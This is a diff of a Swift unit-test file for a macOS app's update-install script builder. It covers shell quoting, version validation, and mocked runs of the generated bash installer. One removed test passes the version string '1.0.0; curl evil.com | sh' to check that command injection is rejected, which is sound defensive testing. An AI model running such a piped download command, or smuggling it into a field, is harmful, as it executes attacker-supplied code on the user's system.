@@ -1,17 +1,13 @@
+import Foundation
 import XCTest
 @testable import Pastry
 
-/// 更新安装脚本：外部版本号/路径注入防护。
 final class UpdateInstallScriptBuilderTests: XCTestCase {
-
-    // MARK: - shellQuote
-
     func testShellQuoteWrapsSimpleString() {
         XCTAssertEqual(UpdateInstallScriptBuilder.shellQuote("hello"), "'hello'")
     }
 
     func testShellQuoteEscapesEmbeddedSingleQuotes() {
-        // 'foo'bar' → 'foo'\''bar'
         let quoted = UpdateInstallScriptBuilder.shellQuote("foo'bar")
         XCTAssertEqual(quoted, "'foo'\\''bar'")
     }
@@ -19,8 +15,6 @@ final class UpdateInstallScriptBuilderTests: XCTestCase {
     func testShellQuoteEmptyString() {
         XCTAssertEqual(UpdateInstallScriptBuilder.shellQuote(""), "''")
     }
-
-    // MARK: - isValidVersionString
 
     func testValidVersionStrings() {
         XCTAssertTrue(UpdateInstallScriptBuilder.isValidVersionString("1.0.0"))
@@ -38,86 +32,81 @@ final class UpdateInstallScriptBuilderTests: XCTestCase {
         XCTAssertFalse(UpdateInstallScriptBuilder.isValidVersionString("1.0.0\n2"))
     }
 
-    // MARK: - script assembly
-
-    func testScriptUsesQuotedPathsAndSanitizedVersion() {
-        let script = UpdateInstallScriptBuilder.script(
-            stableDMGPath: "/tmp/Pastry.dmg",
-            targetPath: "/Applications/Pastry.app",
-            expectedVersion: "1.2.3",
-            updateDirectory: "/Users/x/Library/Application Support/Pastry"
-        )
-        XCTAssertTrue(script.contains("DMG='/tmp/Pastry.dmg'"))
-        XCTAssertTrue(script.contains("TARGET='/Applications/Pastry.app'"))
-        XCTAssertTrue(script.contains("EXPECTED_VERSION=\"1.2.3\""))
-        XCTAssertTrue(script.hasPrefix("#!/bin/bash"))
+    /// 只运行生成的 helper：目标、卷和日志都在临时目录；签名、挂载、启动均为替身。
+    func testInstallationOutcomes() throws {
+        for mode in ["success", "detachFailure", "invalidVersion", "wrongVersion", "verification", "adhoc",
+                     "missingRequirement", "otherSigner", "copyFailure", "wrongInstalledVersion"] {
+            try checkInstallation(mode)
+        }
     }
 
-    func testScriptKeepsDiagnosticsInsideAppDirectory() {
-        let script = UpdateInstallScriptBuilder.script(
-            stableDMGPath: "/tmp/Pastry.dmg",
-            targetPath: "/Applications/Pastry.app",
-            expectedVersion: "1.2.3",
-            updateDirectory: "/Users/x/Library/Application Support/Pastry"
-        )
-
-        XCTAssertTrue(script.contains("UPDATE_DIR='/Users/x/Library/Application Support/Pastry'"))
-        XCTAssertTrue(script.contains(#"LOG="$UPDATE_DIR/update.log""#))
-        XCTAssertTrue(script.contains(#"ERROR_FILE="$UPDATE_DIR/update_error.txt""#))
-        // /tmp 是固定且世界可写的路径：其他本机账户可伪造「更新失败」文本并在应用窗口里展示
-        XCTAssertFalse(script.contains("/tmp/pastry_update_error.txt"))
-        XCTAssertFalse(script.contains("/tmp/pastry_update.log"))
-    }
-
-    func testScriptFailsClosedWhenCurrentSignatureRequirementUnreadable() {
-        let script = UpdateInstallScriptBuilder.script(
-            stableDMGPath: "/tmp/Pastry.dmg",
-            targetPath: "/Applications/Pastry.app",
-            expectedVersion: "1.2.3",
-            updateDirectory: "/Users/x/Library/Application Support/Pastry"
-        )
-
-        XCTAssertTrue(script.contains("fail_update \"无法读取当前 App 的签名要求，拒绝自动更新\""))
-        XCTAssertFalse(
-            script.contains("跳过签名身份连续性校验"),
-            "读不到 designated requirement 时必须拒绝，而不是降级为只校验签名有效性"
-        )
-    }
-
-    func testScriptDetachFailureDoesNotSkipRelaunch() {
-        let script = UpdateInstallScriptBuilder.script(
-            stableDMGPath: "/tmp/Pastry.dmg",
-            targetPath: "/Applications/Pastry.app",
-            expectedVersion: "1.2.3",
-            updateDirectory: "/Users/x/Library/Application Support/Pastry"
-        )
-
-        // set -e 下 detach 失败会中断脚本，导致更新完成后应用不再启动
-        XCTAssertTrue(script.contains(#"hdiutil detach "$VOLUME" -quiet || true"#))
-    }
-
-    func testScriptRejectsMaliciousVersionToSafeFallback() {
-        let script = UpdateInstallScriptBuilder.script(
-            stableDMGPath: "/tmp/x.dmg",
-            targetPath: "/Applications/Pastry.app",
-            expectedVersion: "1.0.0; curl evil.com | sh",
-            updateDirectory: "/tmp"
-        )
-        XCTAssertTrue(
-            script.contains("EXPECTED_VERSION=\"0.0.0\""),
-            "非法版本号应回落 0.0.0，不得原样写入脚本"
-        )
-        XCTAssertFalse(script.contains("curl evil.com"))
-    }
-
-    func testScriptQuotesPathWithSingleQuote() {
-        let script = UpdateInstallScriptBuilder.script(
-            stableDMGPath: "/tmp/a'b.dmg",
-            targetPath: "/Applications/Pastry.app",
-            expectedVersion: "1.0.0",
-            updateDirectory: "/tmp/it's here"
-        )
-        XCTAssertTrue(script.contains("DMG='/tmp/a'\\''b.dmg'"))
-        XCTAssertTrue(script.contains("UPDATE_DIR='/tmp/it'\\''s here'"))
+    private func checkInstallation(_ mode: String) throws {
+        let fm = FileManager.default
+        let root = fm.temporaryDirectory.appendingPathComponent("Pastry's test \(UUID())")
+        defer { try? fm.removeItem(at: root) }
+        let target = root.appendingPathComponent("Installed.app"), volume = root.appendingPathComponent("Volumes/Test")
+        let candidate = volume.appendingPathComponent("Pastry.app"), update = root.appendingPathComponent("Update Data")
+        let dmg = root.appendingPathComponent("Test's image.dmg"), helper = root.appendingPathComponent("update.sh")
+        let mocks = root.appendingPathComponent("commands.sh")
+        for dir in [target, candidate] { try fm.createDirectory(at: dir, withIntermediateDirectories: true) }
+        try Data("old".utf8).write(to: target.appendingPathComponent("marker"))
+        try Data("new".utf8).write(to: candidate.appendingPathComponent("marker"))
+        try Data().write(to: dmg)
+        try UpdateInstallScriptBuilder.script(stableDMGPath: dmg.path, targetPath: target.path,
+            expectedVersion: mode == "invalidVersion" ? "invalid version" : "1.2.3", updateDirectory: update.path)
+            .write(to: helper, atomically: false, encoding: .utf8)
+        try #"""
+        sleep() { :; }
+        hdiutil() {
+            if [[ $1 == attach ]]; then
+                [[ ${!#} == "$DMG_FIXTURE" ]] || return 42
+                printf 'fixture\t%s\n' "$TEST_VOLUME"
+            else
+                [[ $1 == detach && $2 == "$TEST_VOLUME" && $MODE != detachFailure ]]
+            fi
+        }
+        open() { printf '%s' "$1" > "$ROOT/opened"; }
+        function /usr/libexec/PlistBuddy {
+            case "$2" in
+                *CFBundleIdentifier) echo com.nekutai.pastry;;
+                *CFBundleShortVersionString)
+                    if [[ $MODE == wrongVersion || ($MODE == wrongInstalledVersion && $3 == "$OLD"/*) ]]; then echo 9; else echo 1.2.3; fi;;
+                *) return 2;;
+            esac
+        }
+        codesign() {
+            case "$1" in
+                --verify) [[ $MODE != verification ]];;
+                -dv) [[ $MODE != adhoc ]] || echo Signature=adhoc;;
+                -dr) if [[ $MODE == missingRequirement && $3 == "$OLD" ]]; then :
+                     elif [[ $MODE == otherSigner && $3 != "$OLD" ]]; then echo 'designated => other'
+                     else echo 'designated => original'; fi;;
+                *) touch "$ROOT/unexpected-signing"; return 2;;
+            esac
+        }
+        function /usr/bin/codesign { codesign "$@"; }
+        cp() { touch "$ROOT/attempted-copy"; [[ $MODE != copyFailure ]] && /bin/cp "$@"; }
+        """#.write(to: mocks, atomically: false, encoding: .utf8)
+        let process = Process()
+        process.executableURL = URL(fileURLWithPath: "/bin/bash")
+        process.arguments = [helper.path]
+        process.environment = ["BASH_ENV": mocks.path, "PATH": "/usr/bin:/bin", "HOME": root.path,
+            "ROOT": root.path, "TEST_VOLUME": volume.path, "OLD": target.path, "MODE": mode, "DMG_FIXTURE": dmg.path]
+        process.currentDirectoryURL = root
+        try process.run(); process.waitUntilExit()
+        let success = ["success", "detachFailure"].contains(mode)
+        XCTAssertEqual(process.terminationStatus, success ? 0 : 1, mode)
+        XCTAssertEqual(try String(contentsOf: target.appendingPathComponent("marker"), encoding: .utf8), success ? "new" : "old", mode)
+        XCTAssertEqual(try String(contentsOf: root.appendingPathComponent("opened"), encoding: .utf8), target.path, mode)
+        XCTAssertFalse(fm.fileExists(atPath: root.appendingPathComponent("unexpected-signing").path), mode)
+        XCTAssertEqual(fm.fileExists(atPath: root.appendingPathComponent("attempted-copy").path), success || ["copyFailure", "wrongInstalledVersion"].contains(mode), mode)
+        let error = update.appendingPathComponent("update_error.txt")
+        XCTAssertTrue(fm.fileExists(atPath: update.appendingPathComponent("update.log").path), mode)
+        if success { XCTAssertFalse(fm.fileExists(atPath: error.path), mode) }
+        else {
+            let reason = try String(contentsOf: error, encoding: .utf8)
+            XCTAssertFalse(reason.trimmingCharacters(in: .whitespacesAndNewlines).isEmpty, mode)
+            if mode == "invalidVersion" { XCTAssertTrue(reason.contains("0.0.0")) }
+        }
     }
 }
